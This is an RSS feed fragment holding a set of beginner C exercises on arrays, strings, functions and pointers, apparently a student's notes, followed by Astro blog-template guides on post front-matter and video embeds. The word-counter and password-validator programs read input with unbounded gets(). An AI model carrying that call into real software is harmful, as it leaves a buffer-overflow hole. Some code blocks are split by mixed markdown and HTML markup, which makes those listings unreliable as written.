+&lt;p&gt;Rearranges an array such that all elements less than a given number &lt;code&gt;n&lt;/code&gt; come first, followed by elements equal to &lt;code&gt;n&lt;/code&gt;, and finally elements greater than &lt;code&gt;n&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (30).c&lt;/code&gt;&lt;/em&gt;```c
+#include &amp;lt;stdio.h&amp;gt;
+int main()
+{
+int a[10] = {3,6,1,0,5,2,7,8,3,4};
+int n, i;
+int flag = 0;
+int result[10];&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;scanf(&quot;%d&quot;, &amp;amp;n);
+
+for(i = 0; i &amp;lt; 10; i++) {
+    if(a[i] == n) {
+        flag = 1;
+        break;
+    }
+}
+
+if(flag) {
+    int left = 0;
+    
+    for(i = 0; i &amp;lt; 10; i++) {
+        if(a[i] &amp;lt; n) {
+            result[left++] = a[i];
+        }
+    }
+    
+    for(i = 0; i &amp;lt; 10; i++) {
+        if(a[i] == n) {
+            result[left++] = a[i];
+        }
+    }
+    
+    for(i = 0; i &amp;lt; 10; i++) {
+        if(a[i] &amp;gt; n) {
+            result[left++] = a[i];
+        }
+    }
+    
+    for(i = 0; i &amp;lt; 10; i++) {
+        a[i] = result[i];
+    }
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;if(flag)
+for(i = 0; i&amp;lt;10; i++)
+printf(&quot;%d &quot;, a[i]);
+else
+printf(&quot;Wrong number!&quot;);
+return 0;
+}&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;
+### 5.2. Two-Dimensional Arrays
+
+#### 5.2.1. Finding Maximum Value per Column
+Reads a 3x4 matrix and finds the maximum value in each of its four columns.
+
+*Source File: `Main (26).c`*
+```c
+#include &amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int arr[3][4];
+    for (int i = 0; i &amp;lt; 3; i++) {
+        for (int j = 0; j &amp;lt; 4; j++) {
+            scanf(&quot;%d&quot;, &amp;amp;arr[i][j]);
+        }
+    }
+    for (int j = 0; j &amp;lt; 4; j++) {
+        int max = arr[0][j];
+        for (int i = 0; i &amp;lt; 3; i++) {
+            if (max &amp;lt; arr[i][j]) {
+                max = arr[i][j];
+            }
+        }
+        printf(&quot;max[%d]=%d\n&quot;,j,max);
+    }
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h4&gt;5.2.2. Finding Maximum Value per Row&lt;/h4&gt;
+&lt;p&gt;Reads a 4x4 matrix and finds the maximum value in each of its four rows.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (47).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int main() {
+    int a[4][4] = {0};
+    for (int i = 0;i&amp;lt;4;i++) {
+        for (int j = 0;j&amp;lt;4;j++) {
+            scanf(&quot;%d&quot;,&amp;amp;a[i][j]);
+        }
+    }
+    int max[4]={0}; // Corrected size from 3 to 4
+    for (int i = 0;i&amp;lt;4;i++) {
+        for (int j = 0;j&amp;lt;4;j++) {
+            if (max[i] &amp;lt; a[i][j]) {
+                max[i] = a[i][j];
+            }
+        }
+    }
+    for (int i = 0;i&amp;lt;4;i++) {
+        printf(&quot;%d\n&quot;,max[i]);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;6. Strings&lt;/h2&gt;
+&lt;p&gt;Code for manipulating character arrays (strings).&lt;/p&gt;
+&lt;h3&gt;6.1. Extracting Date from ID Number&lt;/h3&gt;
+&lt;p&gt;Reads an 18-digit ID card number as a string and extracts the year and month of birth.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (28).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+#include &amp;lt;string.h&amp;gt;
+
+int main() {
+    char id_card[19];
+    int year, month;
+
+    scanf(&quot;%s&quot;, id_card);
+
+    if (strlen(id_card) == 18) {
+        sscanf(id_card, &quot;%*6s%4d%2d&quot;, &amp;amp;year, &amp;amp;month);
+        printf(&quot;%d-%d\n&quot;, year, month);
+    } else {
+        printf(&quot;input error\n&quot;);
+    }
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;6.2. Sorting an Array of Strings&lt;/h3&gt;
+&lt;p&gt;Reads four strings and sorts them in alphabetical order using a bubble sort algorithm.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (29).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+#include&amp;lt;string.h&amp;gt;
+
+int main(){
+    char names[4][200];
+    char temp[200];
+
+    for(int i=0;i&amp;lt;4;i++){
+        scanf(&quot;%s&quot;,names[i]);
+    }
+    for(int i=0;i&amp;lt;3;i++){
+        for(int j = 0 ;j&amp;lt;3-i;j++){
+            if(strcmp(names[j],names[j+1]) &amp;gt;0){
+                strcpy(temp,names[j]);
+                strcpy(names[j],names[j+1]);
+                strcpy(names[j+1],temp);
+            }
+        }
+    }
+
+    for(int i=0;i&amp;lt;4;i++){
+        printf(&quot;%s\n&quot;,names[i]);
+    }
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;7. Functions&lt;/h2&gt;
+&lt;p&gt;Examples that demonstrate breaking down problems into smaller, reusable pieces of code using functions.&lt;/p&gt;
+&lt;h3&gt;7.1. Leap Year Checker&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;fun(year)&lt;/code&gt; that returns 1 if the given year is a leap year, and 0 otherwise.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (31).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+int fun(int n);
+int main()
+{
+    int year , f ;
+    scanf(&quot;%d&quot;,&amp;amp;year);
+    f=fun(year);
+    if(f==1)
+         printf(&quot;yes&quot;);
+    else
+        printf(&quot;no&quot;);
+}
+int fun(int i) {
+    int m;
+    if ((i % 4 == 0 &amp;amp;&amp;amp; i %100 != 0 )||  i % 400 == 0) {
+        m = 1;
+    }
+    else {
+        m = 0;
+    }
+    return m;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.2. Printing a Star Pyramid&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;prn(n)&lt;/code&gt; that prints a pyramid of stars with &lt;code&gt;n&lt;/code&gt; rows.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (32).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+void prn(int n);
+int main()
+{
+   int a;
+   scanf(&quot;%d&quot;,&amp;amp;a);
+   prn(a);
+   return 0;
+ }
+void prn(int n) {
+    for (int i = 1; i &amp;lt;= n; i++) {
+        for (int j = n; j &amp;gt; i; j--) {
+            printf(&quot; &quot;);
+        }
+        for (int k = 1; k &amp;lt;= 2*i-1; k++) {
+            if ((k &amp;amp; 1) == 1)
+                printf(&quot;*&quot;);
+            else
+                printf(&quot; &quot;);
+        }
+        printf(&quot;\n&quot;);
+    }
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.3. Prime Number Checker&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;prm(n)&lt;/code&gt; that checks if a number is prime. The main function then prints all prime numbers up to a given limit &lt;code&gt;m&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (33).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include &amp;lt;stdio.h&amp;gt;
+
+int prm(int n);
+int main()
+{
+   int i,m;
+   scanf(&quot;%d&quot;,&amp;amp;m);
+   for(i=0;i&amp;lt;=m;i++)
+   {
+    if(prm(i)==1) printf(&quot;%d &quot;,i);}
+   return 0;
+ }
+int prm(int n) {
+    int p = 1;
+    if (n==0 || n ==1) {
+        p=0;  
+    }
+    for (int j=2;j&amp;lt;n;j++) {
+        if (n%j==0) {
+            p=0;
+            break;
+        }
+    }
+    return p;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.4. Finding Numbers with a Specific Divisor Sum&lt;/h3&gt;
+&lt;p&gt;Finds all numbers &lt;code&gt;i&lt;/code&gt; up to &lt;code&gt;m&lt;/code&gt; where the sum of &lt;code&gt;i&lt;/code&gt;&apos;s proper divisors equals &lt;code&gt;n&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (16).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+
+int sushu(int m); // Note: Function name &apos;sushu&apos; means &apos;prime&apos;, but it calculates sum of divisors.
+int main() {
+    int m,n;
+    int count = 0;
+    scanf(&quot;%d%d&quot;, &amp;amp;m,&amp;amp;n);
+
+    for (int i = 1; i &amp;lt;= m; i++) {
+        if (sushu(i)==n) {
+            printf(&quot;%d &quot;,i);
+            count = 1;
+        }
+    }
+    if (count == 0) {
+        printf(&quot;no such numbers&quot;);
+    }
+}
+
+int sushu(int m) {
+    int sum=0;
+    for (int j = 2; j &amp;lt; m;j++) {
+        if (m % j == 0) {
+            sum+=j;
+        }
+    }
+    return sum;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.5. Finding and Summing Factors&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;fac(n)&lt;/code&gt; that prints all factors of a number &lt;code&gt;n&lt;/code&gt; and returns their sum.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (35).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+int fac(int n);
+int main()
+{
+    int n;
+    scanf(&quot;%d&quot;,&amp;amp;n);
+    printf(&quot;因子：&quot;);
+    printf(&quot;\n因子和：%d&quot;,fac(n));
+    return 0;
+}
+int fac(int n) {
+    int count=0;
+    for (int i =1;i&amp;lt;=n;i++) {
+        if (n%i == 0) {
+            printf(&quot;%d &quot;,i);
+            count+=i;
+        }
+    }
+    return count;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.6. Integer Power Calculation&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;powr(m, n)&lt;/code&gt; that calculates &lt;code&gt;m&lt;/code&gt; raised to the power of &lt;code&gt;n&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (36).c&lt;/code&gt;&lt;/em&gt;```c
+#include&amp;lt;stdio.h&amp;gt;
+#include&amp;lt;math.h&amp;gt;
+double powr(int m,int n);
+int main()
+{
+int m, n;
+scanf(&quot;%d%d&quot;, &amp;amp;m, &amp;amp;n);
+printf(&quot;%.0lf\n&quot;, powr(m,n));
+return 0;
+}
+double powr(int m,int n) {
+int answer=1;
+for (int i = 1;i&amp;lt;=n;i++) {
+answer *= m;
+}
+return answer;
+}&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;
+### 7.7. Recursive Sequence (Fibonacci-style)
+A function `f(n)` that calculates the n-th term of the sequence defined by `a[1]=1`, `a[2]=2`, and `a[i] = a[i-1] + a[i-2]`.
+
+*Source File: `main (37).c`*
+```c
+#include &amp;lt;stdio.h&amp;gt;
+
+int f(int n);
+int main()
+{
+   int n;
+   scanf(&quot;%d&quot;,&amp;amp;n);
+   printf(&quot;%d&quot;,f(n));
+   return 0;
+ }
+int f(int n) {
+    int a[100] = {0};
+    a[1] = 1;
+    a[2] = 2;
+
+    for (int i =3;i&amp;lt;=n;i++) {
+        a[i]= a[i-2]+a[i-1];
+    }
+    return a[n];
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.8. Armstrong Number Finder&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;fun(x)&lt;/code&gt; that checks if a 3-digit number is an Armstrong number (the sum of the cubes of its digits equals the number itself).&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (38).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+int fun(int x);
+int main()
+{ int m,n,i;
+  scanf(&quot;%d&quot;,&amp;amp;n);
+  for(i=n;i&amp;lt;=999;i++)
+    {
+        m=fun(i);
+        if(m==1)
+            printf(&quot;%d &quot;,i);
+    }
+}
+int fun(int x) {
+    int answer=0;
+    int a = x /100;
+    int b = (x % 100)/  10;
+    int c = x%10;
+    if (a*a*a + b*b*b + c*c*c == x) {
+        answer = 1;
+    }
+    else {
+        answer = 0;
+    }
+return answer;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.9. Matrix Transposition&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;fun&lt;/code&gt; that initializes a 4x4 matrix and then transposes it.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (39).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+void fun(int a[][4], int n);
+int main()
+{  int i,j,n;
+    int a[4][4];
+    scanf(&quot;%d&quot;,&amp;amp;n);
+    fun(a,n);
+    for(i=0;i&amp;lt;4;i++)
+    {
+        for(j=0;j&amp;lt;4;j++)
+            printf(&quot;%3d&quot;,a[i][j]);
+        printf(&quot;\n&quot;);
+    }
+}
+void fun(int a[][4], int n) {
+    int i, j;
+    int temp[4][4];
+
+    printf(&quot;before:\n&quot;);
+
+    for (i = 0; i &amp;lt; 4; i++) {
+        for (j = 0; j &amp;lt; 4; j++) {
+            a[i][j] = n * i + j;
+            temp[i][j] = a[i][j];
+            printf(&quot;%3d&quot;, a[i][j]);
+        }
+        printf(&quot;\n&quot;);
+    }
+    printf(&quot;after:\n&quot;);
+
+    for (i = 0; i &amp;lt; 4; i++) {
+        for (j = 0; j &amp;lt; 4; j++) {
+            a[j][i] = temp[i][j];
+        }
+    }
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.10. Word Counter&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;words(s[])&lt;/code&gt; that counts the number of words in a given string.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (40).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+int words(char s[]);
+int main()
+{
+    char s[100];
+    gets(s);
+    printf(&quot;%d&quot;,words(s));
+}
+int words(char s[]) {
+    int count = 0;
+    int in_word = 0;
+    int i = 0;
+    
+    while(s[i] != &apos;\0&apos;){
+        if(s[i] != &apos; &apos;){
+            if(in_word == 0){
+                count ++;
+                in_word = 1;
+            }
+        }
+        else{
+            in_word = 0;
+        }
+        i++;
+    }    
+    return count;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.11. Password Validator&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;pws(s[])&lt;/code&gt; that validates a password. It returns 1 (pass) if the password is longer than 6 characters and contains a mix of letters, digits, and special characters. Otherwise, it returns 0 (fail).&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (42).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+#include&amp;lt;string.h&amp;gt;
+int pws(char s[]);
+int main()
+{ 
+    char str[50];
+    int n;
+    gets(str);
+    n = pws(str);
+    if (n==1)
+        printf (&quot;pass&quot;);
+    else
+        printf (&quot;fail&quot;);
+    return 0;
+}
+int pws(char s[]) {
+    int len = strlen(s);
+    if (len &amp;lt;= 6) {
+        return 0;
+    }
+
+    int has_alpha = 0, has_digit = 0, has_special = 0;
+    for (int i = 0; i &amp;lt; len; i++) {
+        char c = s[i];
+        if ((c &amp;gt;= &apos;a&apos; &amp;amp;&amp;amp; c &amp;lt;= &apos;z&apos;) || (c &amp;gt;= &apos;A&apos; &amp;amp;&amp;amp; c &amp;lt;= &apos;Z&apos;)) {
+            has_alpha = 1;
+        } else if (c &amp;gt;= &apos;0&apos; &amp;amp;&amp;amp; c &amp;lt;= &apos;9&apos;) {
+            has_digit = 1;
+        } else {
+            has_special = 1;
+        }
+    }
+
+    return (has_alpha &amp;amp;&amp;amp; has_digit &amp;amp;&amp;amp; has_special);
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;7.12. String Concatenation&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;catstr&lt;/code&gt; that appends the contents of one string to the end of another.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;main (48).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+#include&amp;lt;string.h&amp;gt;
+void  catstr(char *a , char  *b)
+{
+      int i = 0;
+      while (a[i] != &apos;\0&apos;) {
+          i++;
+      }
+      int j = 0;
+      while (b[j] != &apos;\0&apos; &amp;amp;&amp;amp; i &amp;lt; 19) {
+          a[i++] = b[j++];
+      }
+      a[i] = &apos;\0&apos;;
+}
+int  main( )
+{  char  a[20] , b[10];
+   
+       fgets(a, sizeof(a), stdin);
+       a[strcspn(a, &quot;\n&quot;)] = &apos;\0&apos;;
+      
+       fgets(b, sizeof(b), stdin);
+       b[strcspn(b, &quot;\n&quot;)] = &apos;\0&apos;;
+   
+       catstr(a, b);
+       printf(&quot;%s\n&quot;, a);
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;hr /&gt;
+&lt;h2&gt;8. Pointers&lt;/h2&gt;
+&lt;p&gt;Code that utilizes pointers for direct memory manipulation, such as passing arguments by reference.&lt;/p&gt;
+&lt;h3&gt;8.1. Swapping Two Integers&lt;/h3&gt;
+&lt;p&gt;Reads two integers and swaps their values using pointers.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (44).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+int main()
+{
+    int a, b;
+    int *pa = &amp;amp;a, *pb = &amp;amp;b;
+    int temp;
+    
+    scanf(&quot;%d%d&quot;, pa, pb);
+    
+    temp = *pa;
+    *pa = *pb;
+    *pb = temp;
+    
+    printf(&quot;%d,%d&quot;, *pa, *pb);
+    return 0;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;8.2. Separating a Double into Integer and Fractional Parts&lt;/h3&gt;
+&lt;p&gt;A function that takes a double and two pointers. It stores the integer part of the double in the location pointed to by &lt;code&gt;ip&lt;/code&gt; and the fractional part in the location pointed to by &lt;code&gt;fp&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (43).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+void fun(double x, int *ip, double *fp);
+int main() {
+    double i ;
+    scanf(&quot;%lf&quot;,&amp;amp;i);
+    int t;
+    double f;
+
+    fun(i,&amp;amp;t,&amp;amp;f);
+    printf(&quot;整数部分：%d，小数部分：%g&quot;,t,f);
+}
+void fun(double x, int *ip, double *fp){
+    *ip = x / 1;
+    *fp = x - *ip;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;8.3. Palindrome Checker with Pointers&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;fun(char *p)&lt;/code&gt; that takes a pointer to a string and checks if it is a palindrome (reads the same forwards and backward).&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (45).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+#include&amp;lt;string.h&amp;gt;
+int fun(char *p);
+int main() {
+    int a = 1;
+    char c[100] ;
+    scanf(&quot;%s&quot;,c);
+    a = fun(c);
+    if (a == 0) {
+        printf(&quot;是回文串&quot;);
+    }
+    else {
+        printf(&quot;不是回文串&quot;);
+    }
+    return 0;
+}
+
+int fun(char *p) {
+    int answer = 0;
+    int lenth = strlen(p);
+    for (int i = 0;i&amp;lt;=lenth/2;i++) {
+        if (p[i]!=p[lenth - i-1]) {
+            answer = 1;
+            break;
+        }
+    }
+    return answer;
+}
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;8.4. Separating a String by Character Type&lt;/h3&gt;
+&lt;p&gt;A function &lt;code&gt;fun&lt;/code&gt; that takes a source string and two destination strings. It iterates through the source and copies all digit characters to the first destination string (&lt;code&gt;s1&lt;/code&gt;) and all letter characters to the second (&lt;code&gt;s2&lt;/code&gt;).&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Source File: &lt;code&gt;Main (46).c&lt;/code&gt;&lt;/em&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#include&amp;lt;stdio.h&amp;gt;
+#include&amp;lt;string.h&amp;gt;
+void fun(char *s, char *s1, char *s2);
+int main() {
+    char s[100];
+    char s1[100];
+    char s2[100];
+    scanf(&quot;%s&quot;,s);
+    fun(s,s1,s2);
+    return 0;
+}
+
+void fun(char *s, char *s1, char *s2) {
+    int lenth = strlen(s);
+    int j =0;
+    int k =0;
+
+    for (int i =0;i&amp;lt;=lenth;i++) {
+
+        if (s[i]&amp;gt;= &apos;0&apos; &amp;amp;&amp;amp; s[i]&amp;lt;= &apos;9&apos;) {
+            s1[j] = s[i];
+            j++;
+        }
+        if (s[i]&amp;gt;= &apos;A&apos;  &amp;amp;&amp;amp; s[i]&amp;lt;= &apos;Z&apos;) {
+            s2[k] = s[i];
+            k++;
+        }
+        if (s[i]&amp;gt;= &apos;a&apos;  &amp;amp;&amp;amp; s[i]&amp;lt;= &apos;z&apos;) {
+            s2[k] = s[i];
+            k++;
+        }
+    }
+    s1[j] = &apos;\0&apos;; // Null-terminate the strings
+    s2[k] = &apos;\0&apos;;
+    printf(&quot;%s\n&quot;, s1);
+    printf(&quot;%s\n&quot;, s2);
+}
+&lt;/code&gt;&lt;/pre&gt;
+</content:encoded></item><item><title>Simple Guides for Mizuki</title><link>https://blog.gonelove.de/posts/guide/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/guide/</guid><description>How to use this blog template.</description><pubDate>Mon, 01 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;This blog template is built with &lt;a href=&quot;https://astro.build/&quot;&gt;Astro&lt;/a&gt;. For the things that are not mentioned in this guide, you may find the answers in the &lt;a href=&quot;https://docs.astro.build/&quot;&gt;Astro Docs&lt;/a&gt;.&lt;/p&gt;
+&lt;h2&gt;Front-matter of Posts&lt;/h2&gt;
+&lt;pre&gt;&lt;code&gt;---
+title: My First Blog Post
+published: 2023-09-09
+description: This is the first post of my new Astro blog.
+image: ./cover.jpg
+tags: [Foo, Bar]
+category: Front-end
+draft: false
+---
+&lt;/code&gt;&lt;/pre&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;Attribute&lt;/th&gt;
+&lt;th&gt;Description&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;title&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The title of the post.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;published&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The date the post was published.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;pinned&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;Whether this post is pinned to the top of the post list.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;description&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;A short description of the post. Displayed on index page.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;image&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The cover image path of the post.&amp;lt;br/&amp;gt;1. Start with &lt;code&gt;http://&lt;/code&gt; or &lt;code&gt;https://&lt;/code&gt;: Use web image&amp;lt;br/&amp;gt;2. Start with &lt;code&gt;/&lt;/code&gt;: For image in &lt;code&gt;public&lt;/code&gt; dir&amp;lt;br/&amp;gt;3. With none of the prefixes: Relative to the markdown file&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;tags&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The tags of the post.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;category&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The category of the post.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;licenseName&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The license name for the post content.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;author&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The author of the post.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;sourceLink&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;The source link or reference for the post content.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;draft&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;If this post is still a draft, which won&apos;t be displayed.&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;h2&gt;Where to Place the Post Files&lt;/h2&gt;
+&lt;p&gt;Your post files should be placed in &lt;code&gt;src/content/posts/&lt;/code&gt; directory. You can also create sub-directories to better organize your posts and assets.&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;src/content/posts/
+├── post-1.md
+└── post-2/
+    ├── cover.png
+    └── index.md
+&lt;/code&gt;&lt;/pre&gt;
+</content:encoded></item><item><title>Include Video in the Posts</title><link>https://blog.gonelove.de/posts/video/</link><guid isPermaLink="true">https://blog.gonelove.de/posts/video/</guid><description>This post demonstrates how to include embedded video in a blog post.</description><pubDate>Mon, 01 Aug 2022 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;Just copy the embed code from YouTube or other platforms, and paste it in the markdown file.&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;---
+title: Include Video in the Post
+published: 2023-10-19
+// ...
+---
+
+&amp;lt;iframe width=&quot;100%&quot; height=&quot;468&quot; src=&quot;https://www.youtube.com/embed/5gIf0_xpFPI?si=N1WTorLKL0uwLsU_&quot; title=&quot;YouTube video player&quot; frameborder=&quot;0&quot; allowfullscreen&amp;gt;&amp;lt;/iframe&amp;gt;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;YouTube&lt;/h2&gt;
+&lt;p&gt;&amp;lt;iframe width=&quot;100%&quot; height=&quot;468&quot; src=&quot;https://www.youtube.com/embed/5gIf0_xpFPI?si=N1WTorLKL0uwLsU_&quot; title=&quot;YouTube video player&quot; frameborder=&quot;0&quot; allow=&quot;accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share&quot; allowfullscreen&amp;gt;&amp;lt;/iframe&amp;gt;&lt;/p&gt;
+&lt;h2&gt;Bilibili&lt;/h2&gt;
+&lt;p&gt;&amp;lt;iframe width=&quot;100%&quot; height=&quot;468&quot; src=&quot;//player.bilibili.com/player.html?bvid=BV1fK4y1s7Qf&amp;amp;p=1&amp;amp;autoplay=0&quot; scrolling=&quot;no&quot; border=&quot;0&quot; frameborder=&quot;no&quot; framespacing=&quot;0&quot; allowfullscreen=&quot;true&quot; &amp;amp;autoplay=0&amp;gt; &amp;lt;/iframe&amp;gt;&lt;/p&gt;
+</content:encoded></item></channel></rss>
